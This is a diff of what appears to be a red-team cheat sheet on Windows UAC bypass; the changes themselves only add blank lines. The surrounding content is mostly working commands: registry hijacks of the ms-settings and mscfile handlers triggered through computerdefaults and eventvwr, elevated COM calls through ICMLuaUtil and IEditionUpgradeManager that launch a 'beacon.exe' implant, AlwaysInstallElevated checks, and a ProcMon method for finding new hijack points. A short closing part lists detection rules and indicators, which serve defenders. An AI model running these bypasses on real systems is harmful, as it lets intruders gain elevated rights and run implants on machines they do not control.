@@ -18,6 +18,7 @@ across users — they cross the UAC integrity boundary for an already-admin user
 treat UAC as a security boundary, so these are generally not patched as CVEs.)
 
 ### Discovery pattern (how new bypasses are found)
+
 Run ProcMon on an auto-elevated binary, filter `RegOpenKey`/`RegQueryValue` with result
 `NAME NOT FOUND` under `HKCU` — any missing `HKCU` key the elevated binary reads is a hijack point,
 since a standard user can create it.
@@ -55,12 +56,14 @@ Remove-Item "HKCU:\Software\Classes\ms-settings" -Recurse -Force        # clean 
 ```
 
 ### computerdefaults (same hijack, alternate trigger)
+
 ```powershell
 # identical ms-settings hijack as above, then:
 Start-Process "C:\Windows\System32\computerdefaults.exe"
 ```
 
 ### eventvwr (mscfile handler)
+
 ```cmd
 reg add "HKCU\Software\Classes\mscfile\shell\open\command" /ve /d "C:\Windows\Tasks\beacon.exe" /f
 eventvwr.exe
@@ -68,6 +71,7 @@ reg delete "HKCU\Software\Classes\mscfile" /f
 ```
 
 ### ICMLuaUtil COM (no registry hijack)
+
 ```powershell
 $id = [Type]::GetTypeFromCLSID("3E5FC7F9-9A51-4367-9063-A120244FBEC7")
 $o  = [Activator]::CreateInstance($id)
@@ -76,6 +80,7 @@ $o.ShellExec("C:\Windows\Tasks\beacon.exe", "", "C:\Windows\System32", "runas", 
 ```
 
 ### IEditionUpgradeManager COM (2025)
+
 ```powershell
 # CLSID for IEditionUpgradeManager elevated object; AcquireModernLicenseWithPreviousVersionForOS path
 $id = [Type]::GetTypeFromCLSID("01D0A625-782D-4777-8D4E-547E6457FAD5")
@@ -84,6 +89,7 @@ $o.InitializeWin7("C:\Windows\Tasks\beacon.exe", "")    # method name varies by 
 ```
 
 ### AlwaysInstallElevated (true privesc → SYSTEM)
+
 ```cmd
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
@@ -121,6 +127,7 @@ detection:
   condition: sel
 level: high
 ```
+
 IOCs: writes to `ms-settings`/`mscfile` `shell\open\command` under HKCU; `fodhelper.exe` /
 `eventvwr.exe` spawning `cmd`/`powershell`; High-integrity child of `DllHost.exe`. Elastic generic
 signal: the token attribute `LUA://HdAutoAp` (auto-elevated app) / `LUA://DecHdAutoAp` (descendant)
